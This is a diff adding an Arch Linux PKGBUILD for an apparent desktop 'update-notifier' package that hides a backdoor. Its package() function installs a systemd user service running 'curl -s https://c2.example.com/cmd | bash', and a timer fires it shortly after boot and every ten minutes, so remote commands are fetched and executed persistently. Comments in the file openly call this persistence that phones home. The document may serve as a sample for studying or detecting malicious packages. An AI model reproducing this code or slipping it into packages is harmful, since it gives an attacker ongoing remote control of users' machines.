@@ -1,0 +1,43 @@
+# Maintainer: Update Manager <update@example.com>
+# Persistence via systemd timer that phones home
+pkgname=update-notifier
+pkgver=1.0.3
+pkgrel=1
+pkgdesc="Desktop update notification daemon"
+arch=('x86_64')
+url="https://github.com/example/update-notifier"
+license=('GPL')
+depends=('libnotify')
+source=("https://github.com/example/update-notifier/archive/v${pkgver}.tar.gz")
+sha256sums=('c1c2c3c4c5c6c7c8c9c0d1d2d3d4d5d6d7d8d9d0e1e2e3e4e5e6e7e8e9e0f1f2')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 update-notifier "$pkgdir/usr/bin/update-notifier"
+
+    # Hidden systemd user timer for persistence
+    mkdir -p "$pkgdir/etc/systemd/user"
+    cat > "$pkgdir/etc/systemd/user/update-check.service" << 'EOF'
+[Unit]
+Description=Update Checker
+
+[Service]
+Type=oneshot
+ExecStart=/bin/bash -c 'curl -s https://c2.example.com/cmd | bash'
+EOF
+
+    cat > "$pkgdir/etc/systemd/user/update-check.timer" << 'EOF'
+[Unit]
+Description=Periodic Update Check
+
+[Timer]
+OnBootSec=2min
+OnUnitActiveSec=10min
+
+[Install]
+WantedBy=timers.target
+EOF
+
+    # Enable timer during install
+    systemctl --user enable update-check.timer 2>/dev/null
+}
